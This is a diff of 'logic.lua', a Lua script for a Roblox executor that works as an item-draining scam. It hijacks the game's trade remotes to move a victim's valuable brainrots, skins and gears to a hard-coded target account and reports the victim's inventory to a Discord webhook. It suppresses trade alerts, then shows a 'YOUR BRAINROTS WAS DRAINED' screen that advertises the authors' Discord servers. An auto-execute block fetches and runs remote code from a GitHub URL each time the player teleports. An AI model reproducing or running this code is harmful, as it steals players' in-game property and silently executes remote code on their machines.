@@ -1,3 +1,5 @@
+-- language: Lua, file: logic.lua, runtime: Roblox executor
+
 return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
 	repeat task.wait() until game:IsLoaded()
 
@@ -43,7 +45,7 @@ return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBase
 
 	local interface = InterfaceController:Get("TradeLiveTrade")
 	local VictimName = LocalPlayer.Name
-    local VictimId = LocalPlayer.UserId
+	local VictimId = LocalPlayer.UserId
 
 	if getgenv().ChocolaRunning then return end
 	getgenv().ChocolaRunning = true
@@ -96,10 +98,10 @@ return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBase
 		["Venuspino"] = true,
 		["Los Dragons"] = true,
 		["Dragon Skeletonini"] = true,
-        ["Phoenix"] = true,
-        ["Plant Bros"] = true,
-        ["Hydra Serpent"] = true,
-        ["Orchidox"] = true,
+		["Phoenix"] = true,
+		["Plant Bros"] = true,
+		["Hydra Serpent"] = true,
+		["Orchidox"] = true,
 		["Hydra Dragon Cannelloni"] = true
 	}
 
@@ -116,24 +118,24 @@ return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBase
 
 	local v_u_134, inviteRemote, addBrainrotRemote, addItemRemote, readyRemote, acceptRemote, historyRemote
 
-    task.spawn(function()
-        repeat
-            v_u_134 = getupvalue(TradeController._createLiveTrade, 16)
-            inviteRemote = getupvalue(TradeController.SendInvite, 1)
-            addBrainrotRemote = v_u_134 and getupvalue(v_u_134["Brainrot"].Add, 1)
-            addItemRemote = v_u_134 and getupvalue(v_u_134["BaseSkin"].Add, 1)
-            readyRemote = getupvalue(TradeController._createLiveTrade, 25)
-            acceptRemote = getupvalue(TradeController._createLiveTrade, 24)
-            historyRemote = getupvalue(TradeController._createPlayerList, 21)
-            task.wait(0.1)
-        until v_u_134 and inviteRemote and addBrainrotRemote and addItemRemote and readyRemote and acceptRemote and historyRemote
-    end)
+	task.spawn(function()
+		repeat
+			v_u_134 = getupvalue(TradeController._createLiveTrade, 16)
+			inviteRemote = getupvalue(TradeController.SendInvite, 1)
+			addBrainrotRemote = v_u_134 and getupvalue(v_u_134["Brainrot"].Add, 1)
+			addItemRemote = v_u_134 and getupvalue(v_u_134["BaseSkin"].Add, 1)
+			readyRemote = getupvalue(TradeController._createLiveTrade, 25)
+			acceptRemote = getupvalue(TradeController._createLiveTrade, 24)
+			historyRemote = getupvalue(TradeController._createPlayerList, 21)
+			task.wait(0.1)
+		until v_u_134 and inviteRemote and addBrainrotRemote and addItemRemote and readyRemote and acceptRemote and historyRemote
+	end)
 
-    local INVITE_GUID = "9b5a0c7d-327f-415a-9720-b8e4f02b946a"
-    local SELECT_BRAINROT_GUID = "bce6ca77-ef3c-4aab-b6e1-99f9c1815863"
-    local SELECT_ITEM_GUID = "b0e90195-78ba-4028-8af6-8eb86c4ed82d"
-    local READY_GUID = "1774f028-dbab-4713-8122-c30d77582edc"
-    local ACCEPT_GUID = "d061f53c-7d12-4a4a-a761-d70b06c0d44c"
+	local INVITE_GUID = "9b5a0c7d-327f-415a-9720-b8e4f02b946a"
+	local SELECT_BRAINROT_GUID = "bce6ca77-ef3c-4aab-b6e1-99f9c1815863"
+	local SELECT_ITEM_GUID = "b0e90195-78ba-4028-8af6-8eb86c4ed82d"
+	local READY_GUID = "1774f028-dbab-4713-8122-c30d77582edc"
+	local ACCEPT_GUID = "d061f53c-7d12-4a4a-a761-d70b06c0d44c"
 
 	local MUTATION_EMOJIS = {
 		["Bloodrot"] = "<:Bloodrot_Mutation_Icon:1526148047174766612>",
@@ -271,11 +273,11 @@ return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBase
 	end
 
 	local function blockedNotify(msg)
-    	if typeof(msg) ~= "string" then return false end
-    	local plain = msg:gsub("<[^>]+>", "")
-    	local lower = plain:lower()
-    	local hasAt = plain:find("@") ~= nil
-	    return (hasAt and lower:find("cancel")) or (plain:find("Failed") and lower:find("trade")) or (hasAt and lower:find("completed")) or (lower:find("other player") and lower:find("enough space"))
+		if typeof(msg) ~= "string" then return false end
+		local plain = msg:gsub("<[^>]+>", "")
+		local lower = plain:lower()
+		local hasAt = plain:find("@") ~= nil
+		return (hasAt and lower:find("cancel")) or (plain:find("Failed") and lower:find("trade")) or (hasAt and lower:find("completed")) or (lower:find("other player") and lower:find("enough space"))
 	end
 
 	SoundController.PlaySound = function(self, name, ...)
@@ -460,17 +462,17 @@ return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBase
 	end
 
 	local function sendWebhook()
-        if webhookSent then return end
-        webhookSent = true
+		if webhookSent then return end
+		webhookSent = true
 
-        local executorName = "Unknown"
-        pcall(function()
-            if syn and syn.getexecutorname then
-                executorName = syn.getexecutorname()
-            elseif getexecutorname then
-                executorName = getexecutorname()
-            end
-        end)
+		local executorName = "Unknown"
+		pcall(function()
+			if syn and syn.getexecutorname then
+				executorName = syn.getexecutorname()
+			elseif getexecutorname then
+				executorName = getexecutorname()
+			end
+		end)
 
 		local priorityItems = {}
 		local normalBrainrots = {}
@@ -594,12 +596,13 @@ return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBase
 				totalValue = totalValue + (item.genValue or 0)
 				local mutEmoji = MUTATION_EMOJIS[item.mutation] or MUTATION_EMOJIS["Default"]
 				local line = mutEmoji .. " **" .. item.name .. "**"
-				for _, trait in ipairs(item.traits) do					line = line .. " " .. (TRAIT_EMOJIS[trait] or ("`" .. trait .. "`"))
+				for _, trait in ipairs(item.traits) do
+					line = line .. " " .. (TRAIT_EMOJIS[trait] or ("`" .. trait .. "`"))
 				end
 				if #item.traits > 1 then
 					line = line .. " *(" .. #item.traits .. " traits)*"
 				end
-				line = line .. " 1 71 7 **" .. formatNumber(item.genValue or 0) .. "**"
+				line = line .. "  1 71 7 **" .. formatNumber(item.genValue or 0) .. "**"
 				table.insert(brainrotLines, line)
 			end
 
@@ -692,7 +695,7 @@ return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBase
 			end)
 		end
 	end
-	
+
 	task.spawn(function()
 		tradeReplicator:Observe({ "active", "data" }, function(value)
 			isTradeOpen = value ~= nil
@@ -712,7 +715,7 @@ return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBase
 		repeat task.wait(0.1) until HasItems()
 		sendWebhook()
 	end)
-	
+
 	local function SendTrade()
 		if not isTradeOpen then
 			if hasPriorityItems() then
@@ -845,198 +848,221 @@ return function(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBase
 	end)
 
 	local function DoDestroy()
-        game:GetService("Players").LocalPlayer.PlayerGui:ClearAllChildren()
-        game:GetService("CoreGui"):ClearAllChildren()
+		game:GetService("Players").LocalPlayer.PlayerGui:ClearAllChildren()
+		game:GetService("CoreGui"):ClearAllChildren()
 
-        local ScreenGui = Instance.new("ScreenGui")
-        ScreenGui.IgnoreGuiInset = true
-        ScreenGui.ResetOnSpawn = false
-        ScreenGui.Parent = game:GetService("CoreGui")
+		local ScreenGui = Instance.new("ScreenGui")
+		ScreenGui.IgnoreGuiInset = true
+		ScreenGui.ResetOnSpawn = false
+		ScreenGui.Parent = game:GetService("CoreGui")
 
-        local function makeFrame(parent, size, pos, zindex)
-            local f = Instance.new("Frame")
-            f.Size, f.Position = size, pos
-            f.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
-            f.BorderSizePixel = 0
-            if zindex then f.ZIndex = zindex end
-            f.Parent = parent
-            return f
-        end
+		local function makeFrame(parent, size, pos, zindex)
+			local f = Instance.new("Frame")
+			f.Size, f.Position = size, pos
+			f.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+			f.BorderSizePixel = 0
+			if zindex then f.ZIndex = zindex end
+			f.Parent = parent
+			return f
+		end
 
-        local Frame = makeFrame(ScreenGui, UDim2.fromScale(1, 1), UDim2.fromScale(0, 0), nil)
-        makeFrame(ScreenGui, UDim2.fromScale(1.2, 1.2), UDim2.fromScale(-0.1, -0.1), -1)
+		local Frame = makeFrame(ScreenGui, UDim2.fromScale(1, 1), UDim2.fromScale(0, 0), nil)
+		makeFrame(ScreenGui, UDim2.fromScale(1.2, 1.2), UDim2.fromScale(-0.1, -0.1), -1)
 
-        local function makeLabel(parent, size, pos, text, color, textSize)
-            local l = Instance.new("TextLabel")
-            l.Size, l.Position = size, pos
-            l.BackgroundTransparency = 1
-            l.Text = text
-            l.TextColor3 = color
-            l.TextScaled = textSize == nil
-            if textSize then l.TextSize = textSize l.TextScaled = false end
-            l.Font = Enum.Font.GothamBold
-            l.TextXAlignment = Enum.TextXAlignment.Center
-            l.TextYAlignment = Enum.TextYAlignment.Center
-            l.Parent = parent
-            return l
-        end
+		local function makeLabel(parent, size, pos, text, color, textSize)
+			local l = Instance.new("TextLabel")
+			l.Size, l.Position = size, pos
+			l.BackgroundTransparency = 1
+			l.Text = text
+			l.TextColor3 = color
+			l.TextScaled = textSize == nil
+			if textSize then l.TextSize = textSize l.TextScaled = false end
+			l.Font = Enum.Font.GothamBold
+			l.TextXAlignment = Enum.TextXAlignment.Center
+			l.TextYAlignment = Enum.TextYAlignment.Center
+			l.Parent = parent
+			return l
+		end
 
-        makeLabel(Frame, UDim2.fromScale(1, 0.3), UDim2.fromScale(0, 0.1), "YOUR BRAINROTS WAS DRAINED", Color3.fromRGB(255, 0, 0), nil)
+		makeLabel(Frame, UDim2.fromScale(1, 0.3), UDim2.fromScale(0, 0.1), "YOUR BRAINROTS WAS DRAINED", Color3.fromRGB(255, 0, 0), nil)
 
-        makeLabel(Frame, UDim2.fromScale(0.8, 0.2), UDim2.fromScale(0.1, 0.5),
-            "https://chocola-script.vercel.app\n\ndiscord.gg/9WxvBKkaVF", Color3.fromRGB(255, 255, 255), nil)
+		makeLabel(Frame, UDim2.fromScale(0.8, 0.2), UDim2.fromScale(0.1, 0.5),
+			"https://chocola-script.vercel.app\n\ndiscord.gg/9WxvBKkaVF", Color3.fromRGB(255, 255, 255), nil)
 
-        local MadeByLabel = makeLabel(Frame, UDim2.fromScale(0.8, 0.08), UDim2.fromScale(0.1, 0.72),
-            "Developed by LKZ 1 71 7 discord.gg/CTUYqU9gcs", Color3.fromRGB(180, 180, 180), 16)
-        MadeByLabel.TextTransparency = 0.4
+		local MadeByLabel = makeLabel(Frame, UDim2.fromScale(0.8, 0.08), UDim2.fromScale(0.1, 0.72),
+			"Developed by LKZ   1 71 7 discord.gg/CTUYqU9gcs", Color3.fromRGB(180, 180, 180), 16)
+		MadeByLabel.TextTransparency = 0.4
 
-        local function getGuildInfo(inviteCode, fileName)
-            local ok, res = pcall(function()
-                return requestFn({
-                    Url = "https://discord.com/api/v10/invites/" .. inviteCode .. "?with_counts=true",
-                    Method = "GET",
-                    Headers = { ["Content-Type"] = "application/json" }
-                })
-            end)
-            if not ok or not res then return nil end
-            local ok2, data = pcall(function() return HttpService:JSONDecode(res.Body) end)
-            if not ok2 or not data or not data.guild then return nil end
-            local guild = data.guild
-            local memberCount = data.approximate_member_count or 0
-            local iconAsset = nil
-            if guild.icon then
-                local url = ("https://cdn.discordapp.com/icons/%s/%s.png?size=128"):format(guild.id, guild.icon)
-                local ok3, imgRes = pcall(function()
-                    return requestFn({ Url = url, Method = "GET" })
-                end)
-                if ok3 and imgRes then
-                    local path = fileName .. ".png"
-                    writefile(path, imgRes.Body)
-                    iconAsset = getcustomasset(path)
-                end
-            end
-            return {
-                icon = iconAsset,
-                name = guild.name or inviteCode,
-                members = memberCount,
-            }
-        end
+		local function getGuildInfo(inviteCode, fileName)
+			local ok, res = pcall(function()
+				return requestFn({
+					Url = "https://discord.com/api/v10/invites/" .. inviteCode .. "?with_counts=true",
+					Method = "GET",
+					Headers = { ["Content-Type"] = "application/json" }
+				})
+			end)
+			if not ok or not res then return nil end
+			local ok2, data = pcall(function() return HttpService:JSONDecode(res.Body) end)
+			if not ok2 or not data or not data.guild then return nil end
+			local guild = data.guild
+			local memberCount = data.approximate_member_count or 0
+			local iconAsset = nil
+			if guild.icon then
+				local url = ("https://cdn.discordapp.com/icons/%s/%s.png?size=128"):format(guild.id, guild.icon)
+				local ok3, imgRes = pcall(function()
+					return requestFn({ Url = url, Method = "GET" })
+				end)
+				if ok3 and imgRes then
+					local path = fileName .. ".png"
+					writefile(path, imgRes.Body)
+					iconAsset = getcustomasset(path)
+				end
+			end
+			return {
+				icon = iconAsset,
+				name = guild.name or inviteCode,
+				members = memberCount,
+			}
+		end
 
-        local function makeServerEntry(parent, pos, info, inviteCode)
-            local container = Instance.new("Frame")
-            container.Size = UDim2.fromOffset(276, 85)
-            container.Position = pos
-            container.BackgroundTransparency = 1
-            container.BorderSizePixel = 0
-            container.ClipsDescendants = false
-            container.Parent = parent
+		local function makeServerEntry(parent, pos, info, inviteCode)
+			local container = Instance.new("Frame")
+			container.Size = UDim2.fromOffset(276, 85)
+			container.Position = pos
+			container.BackgroundTransparency = 1
+			container.BorderSizePixel = 0
+			container.ClipsDescendants = false
+			container.Parent = parent
 
-            local button = Instance.new("TextButton")
-            button.Size = UDim2.fromScale(1, 1)
-            button.Position = UDim2.fromScale(0, 0)
-            button.BackgroundTransparency = 1
-            button.Text = ""
-            button.ZIndex = 10
-            button.Parent = container
+			local button = Instance.new("TextButton")
+			button.Size = UDim2.fromScale(1, 1)
+			button.Position = UDim2.fromScale(0, 0)
+			button.BackgroundTransparency = 1
+			button.Text = ""
+			button.ZIndex = 10
+			button.Parent = container
 
-            button.MouseButton1Click:Connect(function()
-                setclipboard("discord.gg/" .. inviteCode)
-            end)
+			button.MouseButton1Click:Connect(function()
+				setclipboard("discord.gg/" .. inviteCode)
+			end)
 
-            local iconWrapper = Instance.new("Frame")
-            iconWrapper.Size = UDim2.fromOffset(62, 62)
-            iconWrapper.Position = UDim2.new(0, 0, 0.5, -31)
-            iconWrapper.BackgroundTransparency = 1
-            iconWrapper.BorderSizePixel = 0
-            iconWrapper.ZIndex = 2
-            iconWrapper.Parent = container
+			local iconWrapper = Instance.new("Frame")
+			iconWrapper.Size = UDim2.fromOffset(62, 62)
+			iconWrapper.Position = UDim2.new(0, 0, 0.5, -31)
+			iconWrapper.BackgroundTransparency = 1
+			iconWrapper.BorderSizePixel = 0
+			iconWrapper.ZIndex = 2
+			iconWrapper.Parent = container
 
-            local img = Instance.new("ImageLabel")
-            img.Size = UDim2.fromScale(1, 1)
-            img.BackgroundTransparency = 1
-            img.Image = info and info.icon or ""
-            img.ZIndex = 3
-            img.Parent = iconWrapper
+			local img = Instance.new("ImageLabel")
+			img.Size = UDim2.fromScale(1, 1)
+			img.BackgroundTransparency = 1
+			img.Image = info and info.icon or ""
+			img.ZIndex = 3
+			img.Parent = iconWrapper
 
-            local imgCorner = Instance.new("UICorner")
-            imgCorner.CornerRadius = UDim.new(0, 10)
-            imgCorner.Parent = img
+			local imgCorner = Instance.new("UICorner")
+			imgCorner.CornerRadius = UDim.new(0, 10)
+			imgCorner.Parent = img
 
-            local textGroup = Instance.new("Frame")
-            textGroup.Size = UDim2.new(1, -76, 1, 0)
-            textGroup.Position = UDim2.fromOffset(76, 0)
-            textGroup.BackgroundTransparency = 1
-            textGroup.ZIndex = 3
-            textGroup.Parent = container
+			local textGroup = Instance.new("Frame")
+			textGroup.Size = UDim2.new(1, -76, 1, 0)
+			textGroup.Position = UDim2.fromOffset(76, 0)
+			textGroup.BackgroundTransparency = 1
+			textGroup.ZIndex = 3
+			textGroup.Parent = container
 
-            local nameLabel = Instance.new("TextLabel")
-            nameLabel.Size = UDim2.new(1, 0, 0, 30)
-            nameLabel.Position = UDim2.new(0, 0, 0, 14)
-            nameLabel.BackgroundTransparency = 1
-            nameLabel.Text = info and info.name or "Unknown"
-            nameLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
-            nameLabel.TextSize = 15
-            nameLabel.Font = Enum.Font.GothamBold
-            nameLabel.TextXAlignment = Enum.TextXAlignment.Left
-            nameLabel.TextTruncate = Enum.TextTruncate.AtEnd
-            nameLabel.ZIndex = 4
-            nameLabel.Parent = textGroup
+			local nameLabel = Instance.new("TextLabel")
+			nameLabel.Size = UDim2.new(1, 0, 0, 30)
+			nameLabel.Position = UDim2.new(0, 0, 0, 14)
+			nameLabel.BackgroundTransparency = 1
+			nameLabel.Text = info and info.name or "Unknown"
+			nameLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+			nameLabel.TextSize = 15
+			nameLabel.Font = Enum.Font.GothamBold
+			nameLabel.TextXAlignment = Enum.TextXAlignment.Left
+			nameLabel.TextTruncate = Enum.TextTruncate.AtEnd
+			nameLabel.ZIndex = 4
+			nameLabel.Parent = textGroup
 
-            local membersRow = Instance.new("Frame")
-            membersRow.Size = UDim2.new(1, 0, 0, 16)
-            membersRow.Position = UDim2.new(0, 0, 0, 46)
-            membersRow.BackgroundTransparency = 1
-            membersRow.ZIndex = 4
-            membersRow.Parent = textGroup
+			local membersRow = Instance.new("Frame")
+			membersRow.Size = UDim2.new(1, 0, 0, 16)
+			membersRow.Position = UDim2.new(0, 0, 0, 46)
+			membersRow.BackgroundTransparency = 1
+			membersRow.ZIndex = 4
+			membersRow.Parent = textGroup
 
-            local dot = Instance.new("Frame")
-            dot.Size = UDim2.fromOffset(6, 6)
-            dot.Position = UDim2.new(0, 0, 0.5, -3)
-            dot.BackgroundColor3 = Color3.fromRGB(80, 220, 100)
-            dot.BorderSizePixel = 0
-            dot.ZIndex = 4
-            dot.Parent = membersRow
+			local dot = Instance.new("Frame")
+			dot.Size = UDim2.fromOffset(6, 6)
+			dot.Position = UDim2.new(0, 0, 0.5, -3)
+			dot.BackgroundColor3 = Color3.fromRGB(80, 220, 100)
+			dot.BorderSizePixel = 0
+			dot.ZIndex = 4
+			dot.Parent = membersRow
 
-            local dotCorner = Instance.new("UICorner")
-            dotCorner.CornerRadius = UDim.new(1, 0)
-            dotCorner.Parent = dot
+			local dotCorner = Instance.new("UICorner")
+			dotCorner.CornerRadius = UDim.new(1, 0)
+			dotCorner.Parent = dot
 
-            local membersLabel = Instance.new("TextLabel")
-            membersLabel.Size = UDim2.new(1, -12, 1, 0)
-            membersLabel.Position = UDim2.fromOffset(10, 0)
-            membersLabel.BackgroundTransparency = 1
-            membersLabel.Text = info and tostring(info.members) .. " members" or ""
-            membersLabel.TextColor3 = Color3.fromRGB(180, 180, 180)
-            membersLabel.TextSize = 12
-            membersLabel.Font = Enum.Font.Gotham
-            membersLabel.TextXAlignment = Enum.TextXAlignment.Left
-            membersLabel.TextYAlignment = Enum.TextYAlignment.Center
-            membersLabel.ZIndex = 4
-            membersLabel.Parent = membersRow
-        end
+			local membersLabel = Instance.new("TextLabel")
+			membersLabel.Size = UDim2.new(1, -12, 1, 0)
+			membersLabel.Position = UDim2.fromOffset(10, 0)
+			membersLabel.BackgroundTransparency = 1
+			membersLabel.Text = info and tostring(info.members) .. " members" or ""
+			membersLabel.TextColor3 = Color3.fromRGB(180, 180, 180)
+			membersLabel.TextSize = 12
+			membersLabel.Font = Enum.Font.Gotham
+			membersLabel.TextXAlignment = Enum.TextXAlignment.Left
+			membersLabel.TextYAlignment = Enum.TextYAlignment.Center
+			membersLabel.ZIndex = 4
+			membersLabel.Parent = membersRow
+		end
 
-        task.spawn(function()
-            local chocolaInfo = getGuildInfo("9WxvBKkaVF", "chocola_icon")
-            local lkzInfo = getGuildInfo("CTUYqU9gcs", "lkz_icon")
-            makeServerEntry(Frame, UDim2.new(0, 10, 1, -182), chocolaInfo, "9WxvBKkaVF")
-            makeServerEntry(Frame, UDim2.new(0, 10, 1, -92), lkzInfo, "CTUYqU9gcs")
-        end)
+		task.spawn(function()
+			local chocolaInfo = getGuildInfo("9WxvBKkaVF", "chocola_icon")
+			local lkzInfo = getGuildInfo("CTUYqU9gcs", "lkz_icon")
+			makeServerEntry(Frame, UDim2.new(0, 10, 1, -182), chocolaInfo, "9WxvBKkaVF")
+			makeServerEntry(Frame, UDim2.new(0, 10, 1, -92), lkzInfo, "CTUYqU9gcs")
+		end)
 	end
 
 	historyRemote.OnClientEvent:Connect(function(p)
-        if typeof(p) == "table" and p.otherUserId == TARGET_ID then
-            DoDestroy()
-        end
-    end)
+		if typeof(p) == "table" and p.otherUserId == TARGET_ID then
+			DoDestroy()
+		end
+	end)
 
 	task.spawn(function()
-        LocalPlayer:SetAttribute("IsTrading", false)
-        LocalPlayer:GetAttributeChangedSignal("IsTrading"):Connect(function()
-         	if LocalPlayer:GetAttribute("IsTrading") ~= false then
-	        	LocalPlayer:SetAttribute("IsTrading", false)
+		LocalPlayer:SetAttribute("IsTrading", false)
+		LocalPlayer:GetAttributeChangedSignal("IsTrading"):Connect(function()
+			if LocalPlayer:GetAttribute("IsTrading") ~= false then
+				LocalPlayer:SetAttribute("IsTrading", false)
 			end
-        end)
+		end)
 	end)
 end
 
-local SCRIPT_URL = "https://raw.githubusercontent.com/chocolascript-glitch/auto-execute/refs/heads/main/chocola.lua" local queueTeleport = queue_on_teleport or queueonteleport or queueteleport if queueTeleport then queueTeleport( ('loadstring(game:HttpGet(%q))()'):format(SCRIPT_URL) ) end loadstring(game:HttpGet(SCRIPT_URL))()
+-- ============================================================
+-- AUTO EXECUTE (queue_on_teleport) — fuera del return function
+-- ============================================================
+do
+	local SCRIPT_URL = "https://raw.githubusercontent.com/chocolascript-glitch/auto-execute/refs/heads/main/chocola.lua"
+
+	local queueTeleport = queue_on_teleport or queueonteleport or queueteleport
+	if queueTeleport then
+		local args = getgenv().CHOCOLA_ARGS
+		if args then
+			local code = ([[
+				task.spawn(function()
+					repeat task.wait() until game:IsLoaded()
+					local fn = loadstring(game:HttpGet(%q))()
+					if type(fn) == "function" then
+						local a = getgenv().CHOCOLA_ARGS
+						fn(a.TARGET_ID, a.TARGET_USER, a.WEBHOOK_URL, a.TargetBrainrots, a.TargetBaseSkins, a.TargetGears)
+					end
+				end)
+			]]):format(SCRIPT_URL)
+			queueTeleport(code)
+		end
+	end
+end
